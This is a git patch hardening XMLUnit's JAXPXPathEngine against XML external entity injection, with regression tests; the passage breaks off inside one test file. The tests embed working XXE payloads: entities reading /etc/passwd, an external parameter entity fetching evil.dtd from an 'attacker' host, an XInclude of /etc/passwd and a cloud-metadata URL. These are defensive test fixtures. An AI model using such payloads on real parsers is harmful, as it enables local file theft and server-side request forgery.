@@ -1,0 +1,1636 @@
+From 5490bef9756da3dc3579801b9f637e38bfda874c Mon Sep 17 00:00:00 2001
+From: Chainguard Remediation <noreply@chainguard.dev>
+Date: Tue, 8 Dec 2026 09:14:16 -0500
+Subject: [PATCH] parse XPath Source input with a hardened parser
+
+JAXPXPathEngine.selectNodes(String, Source) and
+JAXPXPathEngine.evaluate(String, Source) were open to XML external
+entity injection (CWE-611). Both methods converted the Source into a
+raw SAX InputSource and passed it to XPath.evaluate, so the XPath
+implementation parsed the document with its own unconfigured
+DocumentBuilder. That parser resolves external general entities,
+external parameter entities and external DTDs, so a document could
+make it read local files (also through jar: URLs) or open network
+connections, and the content came back as the XPath result. This
+bypassed the DocumentBuilderFactory hardening that XMLUnit applies
+everywhere else.
+
+Both Source overloads now go through a private chokepoint,
+JAXPXPathEngine.parse(Source). It converts the Source with the
+unchanged Convert.toInputSource, which uses an identity transformation
+without external access for non-stream sources. It then parses the
+result with a namespace aware DocumentBuilder configured by
+DocumentBuilderFactoryConfigurer.Default, so external entity and
+external DTD loading and XInclude are off. The builder also has an
+EntityResolver that resolves every external entity and DTD to empty
+content, never null, which stays a fail-closed backstop for parsers
+that ignore the hardening features. If the factory cannot be created,
+the call throws ConfigurationException; there is no fallback to the
+raw InputSource. Only the parsed Document is passed
+to xpath.evaluate, for the default constructor and for a
+caller-supplied XPathFactory. Parse errors keep the earlier exception
+chain, XMLUnitException(XPathExpressionException(cause)). Public
+signatures, the XPathEngine interface, Convert and the configurers
+are unchanged. Callers that need external entities from trusted
+documents can use Convert.toNode(source, dbf) with the Node overloads.
+
+Regression tests sit in xmlunit-core/src/test/java/org/xmlunit/xpath.
+JAXPXPathEngineXXETest runs file:, http:, jar:, parameter entity and
+external DTD subset payloads through both Source overloads, over seven
+Source kinds and both constructors. It asserts that no sentinel file
+content is returned, that the loopback listener records no connection,
+and that a caller-supplied XPath is never handed an InputSource. It
+also checks that XInclude stays closed.
+JAXPXPathEngineSourceParityTest pins DOMSource, StAXSource, internal
+entity and error behaviour to the base results.
+JAXPXPathEngineUnsupportedFeaturesTest shows that nothing external is
+resolved when the parser refuses every optional feature.
+
+Cve-Finding: CGP-vq2h-256x-3w27
+---
+ .../org/xmlunit/xpath/JAXPXPathEngine.java    |  94 ++-
+ .../JAXPXPathEngineSourceParityTest.java      | 212 +++++++
+ ...AXPXPathEngineUnsupportedFeaturesTest.java | 315 ++++++++++
+ .../xmlunit/xpath/JAXPXPathEngineXXETest.java | 548 ++++++++++++++++++
+ .../xmlunit/xpath/RecordingXPathFactory.java  | 108 ++++
+ .../java/org/xmlunit/xpath/XxeFixture.java    | 212 +++++++
+ 6 files changed, 1486 insertions(+), 3 deletions(-)
+ create mode 100644 xmlunit-core/src/test/java/org/xmlunit/xpath/JAXPXPathEngineSourceParityTest.java
+ create mode 100644 xmlunit-core/src/test/java/org/xmlunit/xpath/JAXPXPathEngineUnsupportedFeaturesTest.java
+ create mode 100644 xmlunit-core/src/test/java/org/xmlunit/xpath/JAXPXPathEngineXXETest.java
+ create mode 100644 xmlunit-core/src/test/java/org/xmlunit/xpath/RecordingXPathFactory.java
+ create mode 100644 xmlunit-core/src/test/java/org/xmlunit/xpath/XxeFixture.java
+
+diff --git a/xmlunit-core/src/main/java/org/xmlunit/xpath/JAXPXPathEngine.java b/xmlunit-core/src/main/java/org/xmlunit/xpath/JAXPXPathEngine.java
+index 293e33f..2dfb24c 100644
+--- a/xmlunit-core/src/main/java/org/xmlunit/xpath/JAXPXPathEngine.java
++++ b/xmlunit-core/src/main/java/org/xmlunit/xpath/JAXPXPathEngine.java
+@@ -13,7 +13,12 @@
+ */
+ package org.xmlunit.xpath;
+ 
++import java.io.IOException;
++import java.io.StringReader;
+ import java.util.Map;
++import javax.xml.parsers.DocumentBuilder;
++import javax.xml.parsers.DocumentBuilderFactory;
++import javax.xml.parsers.ParserConfigurationException;
+ import javax.xml.transform.Source;
+ import javax.xml.xpath.XPath;
+ import javax.xml.xpath.XPathConstants;
+@@ -22,10 +27,15 @@
+ import org.xmlunit.ConfigurationException;
+ import org.xmlunit.XMLUnitException;
+ import org.xmlunit.util.Convert;
++import org.xmlunit.util.DocumentBuilderFactoryConfigurer;
+ import org.xmlunit.util.IterableNodeList;
+ import org.xmlunit.util.XPathFactoryConfigurer;
++import org.w3c.dom.Document;
+ import org.w3c.dom.Node;
+ import org.w3c.dom.NodeList;
++import org.xml.sax.EntityResolver;
++import org.xml.sax.InputSource;
++import org.xml.sax.SAXException;
+ 
+ /**
+  * Simplified access to JAXP's XPath API.
+@@ -55,13 +65,22 @@ public JAXPXPathEngine() {
+ 
+     /**
+      * {@inheritDoc}
++     *
++     * <p>The source is parsed into a DOM document by a namespace
++     * aware {@code DocumentBuilder} that is configured by {@link
++     * DocumentBuilderFactoryConfigurer#Default} and never resolves
++     * external entities, external DTDs or XIncludes. The XPath
++     * expression is then evaluated on that document. If you need
++     * control over the parser, use {@link Convert#toNode(Source,
++     * DocumentBuilderFactory)} and {@link #selectNodes(String,
++     * Node)}.</p>
+      */
+     @Override
+     public Iterable<Node> selectNodes(String xPath, Source s) {
++        Document d = parse(s);
+         try {
+             return new IterableNodeList(
+-                (NodeList) xpath.evaluate(xPath, Convert.toInputSource(s),
+-                                          XPathConstants.NODESET)
++                (NodeList) xpath.evaluate(xPath, d, XPathConstants.NODESET)
+                                         );
+         } catch (XPathExpressionException ex) {
+             throw new XMLUnitException(ex);
+@@ -70,16 +89,85 @@ public Iterable<Node> selectNodes(String xPath, Source s) {
+ 
+     /**
+      * {@inheritDoc}
++     *
++     * <p>The source is parsed into a DOM document by a namespace
++     * aware {@code DocumentBuilder} that is configured by {@link
++     * DocumentBuilderFactoryConfigurer#Default} and never resolves
++     * external entities, external DTDs or XIncludes. The XPath
++     * expression is then evaluated on that document. If you need
++     * control over the parser, use {@link Convert#toNode(Source,
++     * DocumentBuilderFactory)} and {@link #evaluate(String,
++     * Node)}.</p>
+      */
+     @Override
+     public String evaluate(String xPath, Source s) {
++        Document d = parse(s);
+         try {
+-            return xpath.evaluate(xPath, Convert.toInputSource(s));
++            return xpath.evaluate(xPath, d);
+         } catch (XPathExpressionException ex) {
+             throw new XMLUnitException(ex);
+         }
+     }
+ 
++    /**
++     * Parses the source with a parser controlled by XMLUnit so the
++     * XPath implementation is only ever handed an already parsed
++     * document and never parses raw document text with its own,
++     * unconfigured parser.
++     *
++     * <p>The source is turned into an InputSource (using an
++     * identity transformation that doesn't allow external access
++     * for non-stream sources) and parsed into a fresh, namespace
++     * aware document. Internal entity references are expanded the
++     * way the XPath implementation's own parser expands them, but external
++     * entities and external DTDs are never loaded: {@link
++     * DocumentBuilderFactoryConfigurer#Default} switches off their
++     * loading and an entity resolver that resolves every external
++     * entity to empty content makes sure nothing is fetched even if
++     * the parser implementation doesn't support those features.</p>
++     *
++     * @param s the source to parse
++     * @return the parsed document
++     * @throws ConfigurationException if the parser cannot be created
++     * @throws XMLUnitException if the source cannot be parsed
++     */
++    private static Document parse(Source s) {
++        InputSource is = Convert.toInputSource(s);
++        DocumentBuilder b;
++        try {
++            DocumentBuilderFactory f = DocumentBuilderFactoryConfigurer.Default
++                .configure(DocumentBuilderFactory.newInstance());
++            f.setNamespaceAware(true);
++            // safe as external entities are never loaded
++            f.setExpandEntityReferences(true);
++            b = f.newDocumentBuilder();
++        } catch (ParserConfigurationException ex) {
++            throw new ConfigurationException(ex);
++        }
++        b.setEntityResolver(NO_EXTERNAL_ENTITIES);
++        try {
++            return b.parse(is);
++        } catch (SAXException ex) {
++            // same exception chain as when the XPath implementation
++            // parsed the InputSource itself
++            throw new XMLUnitException(new XPathExpressionException(ex));
++        } catch (IOException ex) {
++            throw new XMLUnitException(new XPathExpressionException(ex));
++        }
++    }
++
++    /**
++     * Resolves every external entity and external DTD to empty
++     * content so a document can never make the parser read a file
++     * or open a connection.
++     */
++    private static final EntityResolver NO_EXTERNAL_ENTITIES = new EntityResolver() {
++        @Override
++        public InputSource resolveEntity(String publicId, String systemId) {
++            return new InputSource(new StringReader(""));
++        }
++    };
++
+     /**
+      * {@inheritDoc}
+      */
+diff --git a/xmlunit-core/src/test/java/org/xmlunit/xpath/JAXPXPathEngineSourceParityTest.java b/xmlunit-core/src/test/java/org/xmlunit/xpath/JAXPXPathEngineSourceParityTest.java
+new file mode 100644
+index 0000000..7d0b1d1
+--- /dev/null
++++ b/xmlunit-core/src/test/java/org/xmlunit/xpath/JAXPXPathEngineSourceParityTest.java
+@@ -0,0 +1,212 @@
++/*
++  This file is licensed to You under the Apache License, Version 2.0
++  (the "License"); you may not use this file except in compliance with
++  the License.  You may obtain a copy of the License at
++
++  http://www.apache.org/licenses/LICENSE-2.0
++
++  Unless required by applicable law or agreed to in writing, software
++  distributed under the License is distributed on an "AS IS" BASIS,
++  WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.
++  See the License for the specific language governing permissions and
++  limitations under the License.
++*/
++package org.xmlunit.xpath;
++
++import java.io.StringReader;
++import javax.xml.stream.XMLInputFactory;
++import javax.xml.transform.Source;
++import javax.xml.transform.dom.DOMSource;
++import javax.xml.transform.stax.StAXSource;
++import org.junit.Before;
++import org.junit.Test;
++import org.w3c.dom.Document;
++import org.w3c.dom.Element;
++import org.w3c.dom.Node;
++import org.xmlunit.XMLUnitException;
++import org.xmlunit.builder.Input;
++import org.xmlunit.util.Convert;
++
++import static org.junit.Assert.assertEquals;
++import static org.junit.Assert.assertNotNull;
++import static org.junit.Assert.fail;
++
++/**
++ * Pins the results the {@link javax.xml.transform.Source} accepting
++ * entry points of {@link JAXPXPathEngine} produce for legitimate input,
++ * so a hardening of the way the engine reads its Source keeps them
++ * identical (absolute and relative paths on DOMSources holding a
++ * Document, the document element or a nested element; StAXSource;
++ * reusing a Source; error mapping).
++ */
++public class JAXPXPathEngineSourceParityTest {
++
++    private JAXPXPathEngine engine;
++    private Document doc;
++    private Element root;
++    private Element bar;
++
++    /**
++     * Builds a small document and a fresh engine.
++     */
++    @Before
++    public void setUp() {
++        engine = new JAXPXPathEngine();
++        doc = Convert.toDocument(Input.fromString("<foo><bar>x</bar><baz>y</baz></foo>").build());
++        root = doc.getDocumentElement();
++        bar = (Element) root.getFirstChild();
++    }
++
++    /**
++     * DOMSource holding a Document.
++     */
++    @Test
++    public void domSourceHoldingDocument() {
++        expect(new DOMSource(doc), "/foo", "xy", "foo=xy;");
++        expect(new DOMSource(doc), "/foo/bar", "x", "bar=x;");
++        expect(new DOMSource(doc), "//bar", "x", "bar=x;");
++        expect(new DOMSource(doc), "/*", "xy", "foo=xy;");
++        expect(new DOMSource(doc), "bar", "", "");
++        expect(new DOMSource(doc), ".", "xy", "#document;");
++    }
++
++    /**
++     * DOMSource holding the document element.
++     */
++    @Test
++    public void domSourceHoldingDocumentElement() {
++        expect(new DOMSource(root), "/foo", "xy", "foo=xy;");
++        expect(new DOMSource(root), "/foo/bar", "x", "bar=x;");
++        expect(new DOMSource(root), "//bar", "x", "bar=x;");
++        expect(new DOMSource(root), "/*", "xy", "foo=xy;");
++        expect(new DOMSource(root), "bar", "", "");
++        expect(new DOMSource(root), ".", "xy", "#document;");
++    }
++
++    /**
++     * DOMSource holding a nested element: it is treated as a document of its own.
++     */
++    @Test
++    public void domSourceHoldingNestedElement() {
++        expect(new DOMSource(bar), "/foo", "", "");
++        expect(new DOMSource(bar), "/foo/bar", "", "");
++        expect(new DOMSource(bar), "/bar", "x", "bar=x;");
++        expect(new DOMSource(bar), "//bar", "x", "bar=x;");
++        expect(new DOMSource(bar), "/*", "x", "bar=x;");
++        expect(new DOMSource(bar), "bar", "x", "bar=x;");
++        expect(new DOMSource(bar), ".", "x", "#document;");
++    }
++
++    /**
++     * Input.fromDocument / Input.fromNode builders.
++     */
++    @Test
++    public void inputDomBuilders() {
++        expect(Input.fromDocument(doc).build(), "/foo/baz", "y", "baz=y;");
++        expect(Input.fromNode(bar).build(), "/bar", "x", "bar=x;");
++    }
++
++    /**
++     * StAXSource keeps working.
++     * @throws Exception on setup errors
++     */
++    @Test
++    public void staxSource() throws Exception {
++        XMLInputFactory xif = XMLInputFactory.newInstance();
++        assertEquals("plain", engine.evaluate("/foo", new StAXSource(
++            xif.createXMLStreamReader(new StringReader("<foo>plain</foo>")))));
++        StringBuilder sb = new StringBuilder();
++        for (Node n : engine.selectNodes("/foo", new StAXSource(
++                 xif.createXMLStreamReader(new StringReader("<foo>plain</foo>"))))) {
++            sb.append(n.getTextContent());
++        }
++        assertEquals("plain", sb.toString());
++    }
++
++    /**
++     * The same Source object can be evaluated more than once.
++     */
++    @Test
++    public void sameSourceEvaluatedTwice() {
++        Source s = Input.fromString("<foo><bar>x</bar></foo>").build();
++        assertEquals("x", engine.evaluate("/foo/bar", s));
++        assertEquals("x", engine.evaluate("/foo/bar", s));
++        assertEquals(1, count(engine.selectNodes("//bar", s)));
++        assertEquals(1, count(engine.selectNodes("//bar", s)));
++    }
++
++    /**
++     * Malformed XML keeps mapping to an XMLUnitException with a cause on both entry points.
++     */
++    @Test
++    public void malformedXmlMapsToXMLUnitExceptionWithCause() {
++        try {
++            engine.evaluate("/foo", Input.fromString("<foo>").build());
++            fail("expected XMLUnitException");
++        } catch (XMLUnitException e) {
++            assertNotNull(e.getCause());
++        }
++        try {
++            engine.selectNodes("/foo", Input.fromString("<foo>").build());
++            fail("expected XMLUnitException");
++        } catch (XMLUnitException e) {
++            assertNotNull(e.getCause());
++        }
++    }
++
++    /**
++     * Invalid XPath on a Source keeps mapping to an XMLUnitException with a cause.
++     */
++    @Test
++    public void invalidXPathMapsToXMLUnitExceptionWithCause() {
++        try {
++            engine.evaluate("//li[", Input.fromString("<foo/>").build());
++            fail("expected XMLUnitException");
++        } catch (XMLUnitException e) {
++            assertNotNull(e.getCause());
++        }
++        try {
++            engine.selectNodes("//li[", Input.fromString("<foo/>").build());
++            fail("expected XMLUnitException");
++        } catch (XMLUnitException e) {
++            assertNotNull(e.getCause());
++        }
++    }
++
++    /**
++     * Internal entity references keep being expanded into the
++     * surrounding text node, as when the XPath implementation parsed
++     * the Source itself.
++     */
++    @Test
++    public void internalEntityReferencesAreExpandedIntoTextNodes() {
++        String xml = "<!DOCTYPE foo [<!ENTITY a \"INTERNAL\">]><foo>x&a;y</foo>";
++        assertEquals("xINTERNALy", engine.evaluate("/foo", Input.fromString(xml).build()));
++        StringBuilder sb = new StringBuilder();
++        for (Node n : engine.selectNodes("/foo/text()", Input.fromString(xml).build())) {
++            sb.append('[').append(n.getNodeValue()).append(']');
++        }
++        assertEquals("[xINTERNALy]", sb.toString());
++    }
++
++    private void expect(Source s, String xPath, String expectedValue, String expectedNodes) {
++        assertEquals("evaluate " + xPath, expectedValue, engine.evaluate(xPath, s));
++        StringBuilder sb = new StringBuilder();
++        for (Node n : engine.selectNodes(xPath, s)) {
++            sb.append(n.getNodeName());
++            if (n.getNodeType() != Node.DOCUMENT_NODE) {
++                sb.append('=').append(n.getTextContent());
++            }
++            sb.append(';');
++        }
++        assertEquals("selectNodes " + xPath, expectedNodes, sb.toString());
++    }
++
++    private static int count(Iterable<Node> it) {
++        int c = 0;
++        for (Node n : it) {
++            c++;
++        }
++        return c;
++    }
++}
+diff --git a/xmlunit-core/src/test/java/org/xmlunit/xpath/JAXPXPathEngineUnsupportedFeaturesTest.java b/xmlunit-core/src/test/java/org/xmlunit/xpath/JAXPXPathEngineUnsupportedFeaturesTest.java
+new file mode 100644
+index 0000000..5fe289f
+--- /dev/null
++++ b/xmlunit-core/src/test/java/org/xmlunit/xpath/JAXPXPathEngineUnsupportedFeaturesTest.java
+@@ -0,0 +1,315 @@
++/*
++  This file is licensed to You under the Apache License, Version 2.0
++  (the "License"); you may not use this file except in compliance with
++  the License.  You may obtain a copy of the License at
++
++  http://www.apache.org/licenses/LICENSE-2.0
++
++  Unless required by applicable law or agreed to in writing, software
++  distributed under the License is distributed on an "AS IS" BASIS,
++  WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.
++  See the License for the specific language governing permissions and
++  limitations under the License.
++*/
++package org.xmlunit.xpath;
++
++import java.io.StringReader;
++import java.util.ArrayList;
++import java.util.List;
++import javax.xml.XMLConstants;
++import javax.xml.parsers.DocumentBuilder;
++import javax.xml.parsers.DocumentBuilderFactory;
++import javax.xml.parsers.ParserConfigurationException;
++import javax.xml.transform.Source;
++import org.junit.After;
++import org.junit.AfterClass;
++import org.junit.Before;
++import org.junit.BeforeClass;
++import org.junit.Test;
++import org.w3c.dom.Node;
++import org.xml.sax.InputSource;
++import org.xmlunit.XMLUnitException;
++import org.xmlunit.builder.Input;
++import org.xmlunit.util.DocumentBuilderFactoryConfigurer;
++
++import static org.junit.Assert.assertEquals;
++import static org.junit.Assert.assertFalse;
++import static org.junit.Assert.assertTrue;
++
++/**
++ * The {@link Source} accepting entry points of {@link JAXPXPathEngine}
++ * must not resolve anything external even if the DOM parser
++ * implementation does not support the features {@link
++ * DocumentBuilderFactoryConfigurer#Default} uses to switch off
++ * external entities and DTD loading (the configurer silently skips
++ * unsupported features).
++ *
++ * <p>The tests install a DocumentBuilderFactory that refuses every
++ * feature via the {@code
++ * javax.xml.parsers.DocumentBuilderFactory}
++ * system property, which is process global: it is set before and
++ * restored after every single test.</p>
++ */
++public class JAXPXPathEngineUnsupportedFeaturesTest {
++
++    private static final String DBF_PROPERTY = "javax.xml.parsers.DocumentBuilderFactory";
++    private static final String JDK_DBF =
++        "com.sun.org.apache.xerces.internal.jaxp.DocumentBuilderFactoryImpl";
++
++    private static final XxeFixture FX = new XxeFixture();
++
++    private String oldDbf;
++
++    /**
++     * Starts the shared fixture.
++     * @throws Exception if the fixture cannot be started
++     */
++    @BeforeClass
++    public static void startFixture() throws Exception {
++        FX.start();
++    }
++
++    /**
++     * Stops the shared fixture.
++     */
++    @AfterClass
++    public static void stopFixture() {
++        FX.stop();
++    }
++
++    /**
++     * Installs the feature refusing DocumentBuilderFactory.
++     */
++    @Before
++    public void installFactory() {
++        FX.reset();
++        oldDbf = System.getProperty(DBF_PROPERTY);
++        System.setProperty(DBF_PROPERTY, FeatureRefusingDocumentBuilderFactory.class.getName());
++    }
++
++    /**
++     * Restores the previous DocumentBuilderFactory setting.
++     */
++    @After
++    public void restoreFactory() {
++        if (oldDbf == null) {
++            System.clearProperty(DBF_PROPERTY);
++        } else {
++            System.setProperty(DBF_PROPERTY, oldDbf);
++        }
++    }
++
++    /**
++     * Proves the environment is the one under test: the hardening
++     * features are not applied, so the parser on its own would read
++     * the sentinel file.
++     * @throws Exception on unexpected errors
++     */
++    @Test
++    public void featuresAreReallyNotAppliedByTheParser() throws Exception {
++        DocumentBuilderFactory f = DocumentBuilderFactoryConfigurer.Default
++            .configure(DocumentBuilderFactory.newInstance());
++        assertTrue(f instanceof FeatureRefusingDocumentBuilderFactory);
++        f.setExpandEntityReferences(true);
++        DocumentBuilder b = f.newDocumentBuilder();
++        String xml = "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"" + FX.sentinelUri + "\">]><foo>&xxe;</foo>";
++        String text = b.parse(new InputSource(new StringReader(xml))).getDocumentElement().getTextContent();
++        assertEquals(FX.sentinel, text);
++    }
++
++    /**
++     * External general entity pointing to a local file.
++     */
++    @Test
++    public void externalGeneralEntityIsNotResolved() {
++        assertNothingExternal("<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"" + FX.sentinelUri + "\">]><foo>&xxe;</foo>");
++    }
++
++    /**
++     * External general entity pointing to the loopback listener.
++     */
++    @Test
++    public void httpEntityIsNotFetched() {
++        assertNothingExternal("<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"" + FX.httpBase
++                              + "/latest/meta-data/\">]><foo>&xxe;</foo>");
++    }
++
++    /**
++     * External parameter entity in the internal subset.
++     */
++    @Test
++    public void externalParameterEntityIsNotFetched() {
++        assertNothingExternal("<!DOCTYPE foo [<!ENTITY % ext SYSTEM \"" + FX.httpBase
++                              + "/evil.dtd\"> %ext;]><foo>&leak;</foo>");
++    }
++
++    /**
++     * External DTD subset.
++     */
++    @Test
++    public void externalDtdSubsetIsNotFetched() {
++        assertNothingExternal("<!DOCTYPE foo SYSTEM \"" + FX.httpBase + "/subset.dtd\"><foo>&leak;</foo>");
++    }
++
++    /**
++     * Legitimate documents still evaluate with such a parser.
++     */
++    @Test
++    public void legitimateDocumentsStillWork() {
++        JAXPXPathEngine e = new JAXPXPathEngine();
++        String xml = "<!DOCTYPE foo [<!ENTITY a \"INTERNAL\">]><foo>&a;</foo>";
++        assertEquals("INTERNAL", e.evaluate("/foo", Input.fromString(xml).build()));
++        assertEquals("INTERNAL", text(e.selectNodes("/foo", Input.fromString(xml).build())));
++        assertEquals(0, FX.hits());
++    }
++
++    private void assertNothingExternal(String xml) {
++        JAXPXPathEngine e = new JAXPXPathEngine();
++        List<String> results = new ArrayList<String>();
++        try {
++            results.add(e.evaluate("/foo", Input.fromString(xml).build()));
++        } catch (XMLUnitException ex) {
++            // rejecting the document is fine
++        }
++        try {
++            results.add(text(e.selectNodes("/foo", Input.fromString(xml).build())));
++        } catch (XMLUnitException ex) {
++            // rejecting the document is fine
++        }
++        for (String r : results) {
++            assertFalse("local file content disclosed: " + r, r.contains(FX.sentinel));
++        }
++        assertEquals("connections accepted by the loopback listener " + FX.requests(), 0, FX.hits());
++    }
++
++    private static String text(Iterable<Node> nodes) {
++        StringBuilder sb = new StringBuilder();
++        for (Node n : nodes) {
++            sb.append(n.getTextContent());
++        }
++        return sb.toString();
++    }
++
++    /**
++     * DocumentBuilderFactory that delegates to the JDK's parser but
++     * refuses to set any feature, like a parser that doesn't support
++     * the optional features.
++     */
++    public static class FeatureRefusingDocumentBuilderFactory extends DocumentBuilderFactory {
++        private final DocumentBuilderFactory delegate = newDelegate();
++
++        private static DocumentBuilderFactory newDelegate() {
++            DocumentBuilderFactory f = DocumentBuilderFactory.newInstance(JDK_DBF, null);
++            // keep the JDK's parser from restricting external access
++            // on its own
++            f.setAttribute(XMLConstants.ACCESS_EXTERNAL_DTD, "all");
++            return f;
++        }
++
++        /**
++         * Refuses every feature.
++         * @param name the feature
++         * @param value the value
++         * @throws ParserConfigurationException always
++         */
++        @Override
++        public void setFeature(String name, boolean value) throws ParserConfigurationException {
++            throw new ParserConfigurationException("unsupported feature " + name);
++        }
++
++        /**
++         * Delegates.
++         * @param name the feature
++         * @return the delegate's value
++         * @throws ParserConfigurationException if the delegate throws it
++         */
++        @Override
++        public boolean getFeature(String name) throws ParserConfigurationException {
++            return delegate.getFeature(name);
++        }
++
++        /**
++         * Delegates.
++         * @param name the attribute
++         * @param value the value
++         */
++        @Override
++        public void setAttribute(String name, Object value) {
++            delegate.setAttribute(name, value);
++        }
++
++        /**
++         * Delegates.
++         * @param name the attribute
++         * @return the delegate's value
++         */
++        @Override
++        public Object getAttribute(String name) {
++            return delegate.getAttribute(name);
++        }
++
++        /**
++         * Delegates.
++         * @param b whether to be namespace aware
++         */
++        @Override
++        public void setNamespaceAware(boolean b) {
++            delegate.setNamespaceAware(b);
++        }
++
++        /**
++         * Delegates.
++         * @return the delegate's value
++         */
++        @Override
++        public boolean isNamespaceAware() {
++            return delegate.isNamespaceAware();
++        }
++
++        /**
++         * Delegates.
++         * @param b whether to expand entity references
++         */
++        @Override
++        public void setExpandEntityReferences(boolean b) {
++            delegate.setExpandEntityReferences(b);
++        }
++
++        /**
++         * Delegates.
++         * @return the delegate's value
++         */
++        @Override
++        public boolean isExpandEntityReferences() {
++            return delegate.isExpandEntityReferences();
++        }
++
++        /**
++         * Delegates.
++         * @param b whether to be XInclude aware
++         */
++        @Override
++        public void setXIncludeAware(boolean b) {
++            delegate.setXIncludeAware(b);
++        }
++
++        /**
++         * Delegates.
++         * @return the delegate's value
++         */
++        @Override
++        public boolean isXIncludeAware() {
++            return delegate.isXIncludeAware();
++        }
++
++        /**
++         * Delegates.
++         * @return a builder of the delegate
++         * @throws ParserConfigurationException if the delegate throws it
++         */
++        @Override
++        public DocumentBuilder newDocumentBuilder() throws ParserConfigurationException {
++            return delegate.newDocumentBuilder();
++        }
++    }
++}
+diff --git a/xmlunit-core/src/test/java/org/xmlunit/xpath/JAXPXPathEngineXXETest.java b/xmlunit-core/src/test/java/org/xmlunit/xpath/JAXPXPathEngineXXETest.java
+new file mode 100644
+index 0000000..67cf915
+--- /dev/null
++++ b/xmlunit-core/src/test/java/org/xmlunit/xpath/JAXPXPathEngineXXETest.java
+@@ -0,0 +1,548 @@
++/*
++  This file is licensed to You under the Apache License, Version 2.0
++  (the "License"); you may not use this file except in compliance with
++  the License.  You may obtain a copy of the License at
++
++  http://www.apache.org/licenses/LICENSE-2.0
++
++  Unless required by applicable law or agreed to in writing, software
++  distributed under the License is distributed on an "AS IS" BASIS,
++  WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.
++  See the License for the specific language governing permissions and
++  limitations under the License.
++*/
++package org.xmlunit.xpath;
++
++import java.io.BufferedReader;
++import java.io.File;
++import java.io.FileInputStream;
++import java.io.FileOutputStream;
++import java.io.IOException;
++import java.io.InputStreamReader;
++import java.io.StringReader;
++import java.util.ArrayList;
++import java.util.Collection;
++import java.util.Collections;
++import java.util.HashMap;
++import java.util.List;
++import java.util.Map;
++import javax.xml.parsers.SAXParserFactory;
++import javax.xml.transform.Source;
++import javax.xml.transform.sax.SAXSource;
++import org.junit.AfterClass;
++import org.junit.Before;
++import org.junit.BeforeClass;
++import org.junit.Test;
++import org.junit.runner.RunWith;
++import org.junit.runners.Parameterized;
++import org.junit.runners.Parameterized.Parameters;
++import org.w3c.dom.Node;
++import org.xml.sax.InputSource;
++import org.xml.sax.XMLReader;
++import org.xmlunit.XMLUnitException;
++import org.xmlunit.builder.Input;
++
++import static org.junit.Assert.assertEquals;
++import static org.junit.Assert.assertNull;
++import static org.junit.Assert.assertTrue;
++import static org.junit.Assert.fail;
++import static org.junit.Assume.assumeTrue;
++
++/**
++ * XXE regression tests for the {@link Source} accepting entry points of
++ * {@link JAXPXPathEngine} ({@code selectNodes(String, Source)} and
++ * {@code evaluate(String, Source)}).
++ *
++ * <p>Every test runs against every {@link Source} route the engine
++ * accepts (stream by reader, stream by input stream, system-id only,
++ * SAXSource with and without a caller supplied XMLReader, the
++ * {@link Input} builders) and against engines built with the default
++ * constructor and with a caller supplied {@link javax.xml.xpath.XPathFactory}.
++ * No document content may make any parser read a local file or open
++ * a network connection: the sentinel file content must never show up
++ * in a result and the loopback listener must never accept a
++ * connection.</p>
++ */
++@RunWith(Parameterized.class)
++public class JAXPXPathEngineXXETest {
++
++    // test documents; remote hosts are replaced by the loopback
++    // listener before use
++    private static final String FILE_ENTITY =
++        "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><foo>&xxe;</foo>";
++    private static final String HTTP_ENTITY =
++        "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://remote.invalid/data\">]><foo>&xxe;</foo>";
++    private static final String PARAMETER_ENTITY =
++        "<!DOCTYPE foo [<!ENTITY % ext SYSTEM \"http://attacker/evil.dtd\"> %ext;]>";
++    private static final String XINCLUDE =
++        "<foo xmlns:xi=\"http://www.w3.org/2001/XInclude\"><xi:include href=\"file:///etc/passwd\" parse=\"text\"/></foo>";
++
++    private static final XxeFixture FX = new XxeFixture();
++    private static final List<File> TEMP_DOCS =
++        Collections.synchronizedList(new ArrayList<File>());
++
++    /**
++     * Creates a {@link Source} of one particular kind for a document.
++     */
++    private abstract static class SourceKind {
++        abstract Source create(String xml) throws Exception;
++    }
++
++    /**
++     * Creates the engine under test.
++     */
++    private abstract static class EngineKind {
++        abstract JAXPXPathEngine create(RecordingXPathFactory recorder);
++        abstract boolean usesRecorder();
++    }
++
++    /**
++     * All Source routes crossed with both engine constructors.
++     * @return the parameters
++     */
++    @Parameters(name = "{0} / {1}")
++    public static Collection<Object[]> data() {
++        Map<String, SourceKind> sources = new java.util.LinkedHashMap<String, SourceKind>();
++        sources.put("Input.fromString", new SourceKind() {
++                @Override Source create(String xml) {
++                    return Input.fromString(xml).build();
++                }
++            });
++        sources.put("Input.fromByteArray", new SourceKind() {
++                @Override Source create(String xml) throws Exception {
++                    return Input.fromByteArray(xml.getBytes("UTF-8")).build();
++                }
++            });
++        sources.put("StreamSource(Reader)", new SourceKind() {
++                @Override Source create(String xml) {
++                    return Input.fromReader(new StringReader(xml)).build();
++                }
++            });
++        sources.put("StreamSource(InputStream)", new SourceKind() {
++                @Override Source create(String xml) throws Exception {
++                    return Input.fromStream(new java.io.ByteArrayInputStream(xml.getBytes("UTF-8"))).build();
++                }
++            });
++        sources.put("StreamSource(systemId only)", new SourceKind() {
++                @Override Source create(String xml) throws Exception {
++                    File f = File.createTempFile("xxe-doc", ".xml");
++                    f.deleteOnExit();
++                    TEMP_DOCS.add(f);
++                    FileOutputStream fos = new FileOutputStream(f);
++                    try {
++                        fos.write(xml.getBytes("UTF-8"));
++                    } finally {
++                        fos.close();
++                    }
++                    return Input.fromFile(f).build();
++                }
++            });
++        sources.put("SAXSource(InputSource)", new SourceKind() {
++                @Override Source create(String xml) {
++                    return new SAXSource(new InputSource(new StringReader(xml)));
++                }
++            });
++        sources.put("SAXSource(caller-hardened XMLReader)", new SourceKind() {
++                @Override Source create(String xml) throws Exception {
++                    SAXParserFactory spf = SAXParserFactory.newInstance();
++                    spf.setNamespaceAware(true);
++                    spf.setFeature("http://xml.org/sax/features/external-general-entities", false);
++                    spf.setFeature("http://xml.org/sax/features/external-parameter-entities", false);
++                    spf.setFeature("http://apache.org/xml/features/nonvalidating/load-external-dtd", false);
++                    XMLReader r = spf.newSAXParser().getXMLReader();
